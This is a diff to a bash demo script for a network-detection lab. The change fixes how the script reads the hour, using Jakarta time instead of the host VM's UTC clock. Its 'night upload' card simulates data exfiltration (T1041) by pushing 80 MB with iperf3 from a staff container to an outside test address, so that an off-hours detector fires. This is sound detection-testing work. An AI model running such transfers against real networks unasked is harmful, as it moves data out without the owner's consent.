@@ -94,15 +94,18 @@ run_card() {
     night)
       step "Kartu NIGHT UPLOAD (T1041)"
       if [ "$NIGHT_FORCE" = "1" ]; then
-        warn "override jam: WORK_START=17 WORK_END=23 (sekarang $(date +%H:%M) WIB)"
+        warn "override jam: WORK_START=17 WORK_END=23 (sekarang $(TZ=Asia/Jakarta date '+%H:%M') WIB)"
         echo "  80 MB dari staff -> ext:5201, dideteksi lewat override jam kerja"
         docker exec staff iperf3 -c 203.0.113.81 -p 5201 -n 80M >/dev/null
         engine_cycle detect -e WORK_START=17 -e WORK_END=23
       else
-        local hour
-        hour="$(date +%H)"
+        local hour wib
+        # Host VM berjalan di UTC; kebijakan jam memakai Asia/Jakarta.
+        # Membaca `date +%H` mentah membuat 01:49 WIB terbaca sebagai 18:49.
+        wib="$(TZ=Asia/Jakarta date '+%H:%M')"
+        hour="$(TZ=Asia/Jakarta date +%H)"
         if [ "$hour" -ge 6 ] && [ "$hour" -lt 22 ]; then
-          bad "sekarang $(date +%H:%M) WIB = jam kerja; detektor sengaja diam."
+          bad "sekarang ${wib} WIB = jam kerja; detektor sengaja diam."
           echo "     Pakai: sudo NIGHT_FORCE=1 bash scripts/demo/3-attack.sh night"
           return 1
         fi
